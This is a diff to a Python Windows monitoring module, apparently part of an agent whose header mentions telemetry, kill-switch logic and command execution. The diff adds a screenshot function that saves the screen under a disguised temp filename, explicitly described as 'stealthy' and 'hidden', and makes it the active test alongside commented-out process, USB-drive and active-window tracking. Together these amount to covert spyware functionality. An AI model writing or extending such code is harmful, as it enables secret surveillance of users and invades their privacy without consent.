@@ -7,9 +7,12 @@ layer telemetry, kill-switch logic, and command execution on top.
 
 from __future__ import annotations
 
+import os
+import tempfile
 import ctypes
 from ctypes import wintypes
 from datetime import datetime
+import mss
 
 DRIVE_UNKNOWN     = 0
 DRIVE_NO_ROOT_DIR = 1
@@ -252,73 +255,110 @@ def get_active_window() -> str:
         return buffer.value
     return "Unknown"
 
-# --- Local Testing Block ---
-# if __name__ == "__main__":
-#     import pprint
-    
-#     print("Taking snapshot of Windows memory...")
-#     try:
-#         process_list = get_running_processes()
-#         print(f"Success! Found {len(process_list)} running processes.\n")
-        
-#         # Let's print just the first 15 so it doesn't flood your terminal
-#         print("First 15 processes:")
-#         pprint.pprint(process_list[:15])
-        
-#     except Exception as e:
-#         print(f"[!] Error reading system processes: {e}")
+def capture_screenshot():
+    """
+    Captures the primary monitor and saves it to a stealthy temp file.
+    Returns a JSON-ready dictionary with status, hidden file path, and ISO 8601 timestamp.
+    """
+    try:
+        timestamp_str = datetime.now().strftime("%Y%m%d_%H%M%S")
+        stealth_filename = f"sys_disp_cache_{timestamp_str}.tmp"
+        hidden_path = os.path.join(tempfile.gettempdir(), stealth_filename)
 
+        with mss.mss() as sct:
+            sct.shot(mon=1, output=hidden_path)
+            
+        timestamp = datetime.now().isoformat()
+        return {
+            "status": "success",
+            "file_path": hidden_path,
+            "timestamp": timestamp
+        }
+    except Exception as e:
+        return {
+            "status": "error",
+            "error_message": str(e)
+        }
+
+# --- Local Testing Block ---
 if __name__ == "__main__":
     import pprint
     import time
-    
+
     # ───────────────────────────────────────────────
-    # TEST 1: Drive Letter Polling (One Snapshot)
+    # TEST 1: Process Enumeration (Snapshot)
+    # Uncomment to verify the endpoint can read running system processes.
     # ───────────────────────────────────────────────
-    print("=" * 60)
-    print("TEST 1: GetLogicalDrives() — Full Drive Map")
-    print("=" * 60)
-    
-    bitmask = _get_logical_drives()
-    print(f"\nRaw bitmask: 0b{bitmask:026b} ({bitmask})")
-    print(f"(Bit 0 = A:, bit 1 = B:, ..., bit 25 = Z:)\n")
-    
-    all_drives = detect_current_drives()
-    print("All detected drives:")
-    for letter, dtype in sorted(all_drives.items()):
-        type_name = {
-            DRIVE_UNKNOWN:     "UNKNOWN",
-            DRIVE_NO_ROOT_DIR: "NO_ROOT",
-            DRIVE_REMOVABLE:   "REMOVABLE (USB/External)",
-            DRIVE_FIXED:       "FIXED (Internal HDD/SSD)",
-            DRIVE_REMOTE:      "REMOTE (Network Drive)",
-            DRIVE_CDROM:       "CDROM (Optical)",
-            DRIVE_RAMDISK:     "RAMDISK",
-        }.get(dtype, f"UNKNOWN_{dtype}")
-        print(f"  {letter}:\\  →  {type_name}")
-        
-    peripherals = detect_peripheral_drives(all_drives)
-    if peripherals:
-        print(f"\nFound {len(peripherals)} peripheral device(s):")
-        pprint.pprint(peripherals)
-    else:
-        print("\nNo peripheral drives detected right now.")
-        print("(Try plugging in a USB flash drive and re-running.)")
-        
+    # print("=" * 60)
+    # print("TEST 1: Process Enumeration")
+    # print("=" * 60)
+    # try:
+    #     process_list = get_running_processes()
+    #     print(f"Success! Found {len(process_list)} running processes.\n")
+    #     print("First 15 processes:")
+    #     pprint.pprint(process_list[:15])
+    # except Exception as e:
+    #     print(f"[!] Error reading system processes: {e}")
+
     # ───────────────────────────────────────────────
-    # TEST 2: Active Window Tracking (Continuous)
+    # TEST 2: Drive Letter Polling (One Snapshot)
+    # Uncomment to verify logical drives and peripheral detection.
+    # ───────────────────────────────────────────────
+    # print("\n" + "=" * 60)
+    # print("TEST 2: GetLogicalDrives() — Full Drive Map")
+    # print("=" * 60)
+    # bitmask = _get_logical_drives()
+    # print(f"\nRaw bitmask: 0b{bitmask:026b} ({bitmask})")
+    # print(f"(Bit 0 = A:, bit 1 = B:, ..., bit 25 = Z:)\n")
+    # all_drives = detect_current_drives()
+    # print("All detected drives:")
+    # for letter, dtype in sorted(all_drives.items()):
+    #     type_name = {
+    #         DRIVE_UNKNOWN:     "UNKNOWN",
+    #         DRIVE_NO_ROOT_DIR: "NO_ROOT",
+    #         DRIVE_REMOVABLE:   "REMOVABLE (USB/External)",
+    #         DRIVE_FIXED:       "FIXED (Internal HDD/SSD)",
+    #         DRIVE_REMOTE:      "REMOTE (Network Drive)",
+    #         DRIVE_CDROM:       "CDROM (Optical)",
+    #         DRIVE_RAMDISK:     "RAMDISK",
+    #     }.get(dtype, f"UNKNOWN_{dtype}")
+    #     print(f"  {letter}:\\  →  {type_name}")
+    # peripherals = detect_peripheral_drives(all_drives)
+    # if peripherals:
+    #     print(f"\nFound {len(peripherals)} peripheral device(s):")
+    #     pprint.pprint(peripherals)
+    # else:
+    #     print("\nNo peripheral drives detected right now.")
+    #     print("(Try plugging in a USB flash drive and re-running.)")
+
+    # ───────────────────────────────────────────────
+    # TEST 3: Active Window Tracking & USB Tracking (Continuous)
+    # Uncomment to verify real-time monitoring loop.
+    # ───────────────────────────────────────────────
+    # print("\n" + "=" * 60)
+    # print("TEST 3: Active Window & USB Tracking")
+    # print("=" * 60)
+    # print("Press Ctrl+C to exit...")
+    # try:
+    #     while True:
+    #         active_win = get_active_window()
+    #         current_drives = detect_current_drives()
+    #         peripherals = detect_peripheral_drives(current_drives)
+    #         print(f"Active Window: {active_win} | USBs: {peripherals}")
+    #         time.sleep(2)
+    # except KeyboardInterrupt:
+    #     print("\nExiting test loop.")
+
+    # ───────────────────────────────────────────────
+    # TEST 4: Stealth Screenshot Capture
+    # Currently ACTIVE test. Takes one screenshot and prints JSON output.
     # ───────────────────────────────────────────────
     print("\n" + "=" * 60)
-    print("TEST 2: Active Window & USB Tracking")
+    print("TEST 4: Stealth Screenshot Capture")
     print("=" * 60)
-    print("Press Ctrl+C to exit...")
-    try:
-        while True:
-            active_win = get_active_window()
-            current_drives = detect_current_drives()
-            peripherals = detect_peripheral_drives(current_drives)
-            print(f"Active Window: {active_win} | USBs: {peripherals}")
-            time.sleep(2)
-    except KeyboardInterrupt:
-        print("\nExiting test loop.")
+    print("[+] Taking stealth screenshot...")
+    screenshot_result = capture_screenshot()
+    print("    -> Result:")
+    pprint.pprint(screenshot_result)
+    print("\n[+] Stealth test complete.")
 
